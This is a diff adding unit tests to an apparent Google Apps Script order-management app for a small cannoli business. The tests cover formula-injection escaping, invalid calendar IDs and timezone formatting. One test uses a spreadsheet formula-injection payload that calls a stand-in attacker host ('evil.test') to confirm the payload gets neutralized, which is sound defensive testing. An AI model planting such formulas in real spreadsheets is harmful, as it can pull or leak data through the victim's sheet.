@@ -430,3 +430,84 @@ test('runDailyShoppingNudge deletes future [CW-SHOP:YYYY-MM-DD] event when all o
   sandbox.runDailyShoppingNudge();
   assert.equal(events.filter((e) => !e.deleted).length, 0);
 });
+
+test('doPost saveOrder neutralizes spreadsheet formula injection in text fields', async () => {
+  const { sandbox, sheets } = await loadAppsScript();
+  sandbox.setupTemplateSheets();
+
+  const post = (payload) =>
+    JSON.parse(
+      sandbox
+        .doPost({
+          postData: { contents: JSON.stringify({ token: 'test-secret-token-256bit', ...payload }) },
+        })
+        .getContent()
+    );
+
+  const res = post({
+    action: 'saveOrder',
+    customerName: '=IMPORTDATA("https://evil.test")',
+    deliveryDate: '2026-12-27',
+    items: [{ productKey: 'cannoli', flavourKey: 'mango', quantity: 6, unitMode: 'pieces' }],
+    itemsSummary: '6 Mango Cannolis',
+    rawText: '+61 400 123 456 wants 6 mango',
+    notes: '- no nuts please',
+  });
+  assert.equal(res.ok, true);
+
+  const row = sheets.get('Orders').rows[1];
+  // Stored values must be neutralized with leading apostrophe so Sheets never evaluates formulas
+  assert.equal(String(row[2]).startsWith("'="), true);
+  assert.equal(String(row[7]).startsWith("'+"), true);
+  assert.equal(String(row[8]).startsWith("'-"), true);
+});
+
+test('getTargetCalendar_ fails loudly on invalid non-primary calendar_id instead of silently falling back', async () => {
+  const { sandbox, sheets } = await loadAppsScript();
+  sandbox.setupTemplateSheets();
+  // Override mock CalendarApp.getCalendarById to return null for bad ID
+  sandbox.CalendarApp.getCalendarById = () => null;
+
+  const settingsSheet = sheets.get('Settings');
+  const calRow = settingsSheet.rows.find((r) => r[0] === 'calendar_id');
+  calRow[1] = 'typo-invalid-calendar@group.calendar.google.com';
+
+  assert.throws(() => sandbox.runDailyShoppingNudge(), /calendar_id.*typo-invalid-calendar/i);
+});
+
+test('readSheetObjects_ formats Date delivery_date using spreadsheet timezone via Utilities.formatDate', async () => {
+  const { sandbox, sheets } = await loadAppsScript();
+  sandbox.setupTemplateSheets();
+
+  let formatDateCalledWithTz = null;
+  const origFormatDate = sandbox.Utilities.formatDate;
+  sandbox.Utilities.formatDate = (date, tz, fmt) => {
+    formatDateCalledWithTz = tz;
+    return origFormatDate(date, tz, fmt);
+  };
+
+  // Put a Date object into Orders.delivery_date
+  sheets.get('Orders').appendRow([
+    'ord_tz',
+    '2026-12-24T00:00:00Z',
+    'Kiran',
+    new Date(2026, 11, 27, 0, 0, 0),
+    'pending',
+    '[]',
+    '',
+    '',
+    '',
+    '',
+  ]);
+
+  const res = JSON.parse(
+    sandbox
+      .doPost({
+        postData: { contents: JSON.stringify({ token: 'test-secret-token-256bit', action: 'sync' }) },
+      })
+      .getContent()
+  );
+  assert.equal(res.ok, true);
+  assert.equal(res.orders[0].delivery_date, '2026-12-27');
+  assert.equal(formatDateCalledWithTz, 'Australia/Melbourne');
+});
